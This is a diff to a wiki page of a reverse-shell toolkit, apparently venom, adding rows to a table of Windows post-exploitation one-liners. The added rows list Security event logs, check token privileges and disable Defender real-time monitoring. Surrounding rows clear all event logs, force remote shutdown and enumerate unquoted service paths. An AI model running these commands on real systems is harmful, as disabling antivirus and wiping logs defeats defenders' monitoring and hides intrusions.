@@ -57,6 +57,7 @@
 |cmdline|Description|
 |---|---|
 |Get-EventLog -LogName "System" -newest 10|List last 10 system eventlogs|
+|Get-EventLog -LogName "Security" -newest 10|List last 10 Security eventlogs|
 |Get-EventLog -LogName "Windows Powershell" -newest 10|List last 10 powershell eventlogs|
 |wevtutil el \| Foreach-Object {wevtutil cl "$_"}|Clear windows event logs|
 |cmd /R shutdown /r /c "shutdown_msg" /t shutdown_time|shutdown remote pc|
@@ -73,6 +74,9 @@
 |---|---|
 |$IsClientAdmin = [bool](([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($IsClientAdmin){echo "Running under Administrator Privileges"}Else{write-host "Running under UserLand Privileges"}|Check shell privileges|
 |gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode\|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*"'} \| select PathName,DisplayName,Name|List Remote-Host Unquoted Service Paths.|
+|whoami /priv| To see what tokens we have|
+|Set-MpPreference -DisableRealtimeMonitoring $true|Disable AV Real time Monitoring|
+
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
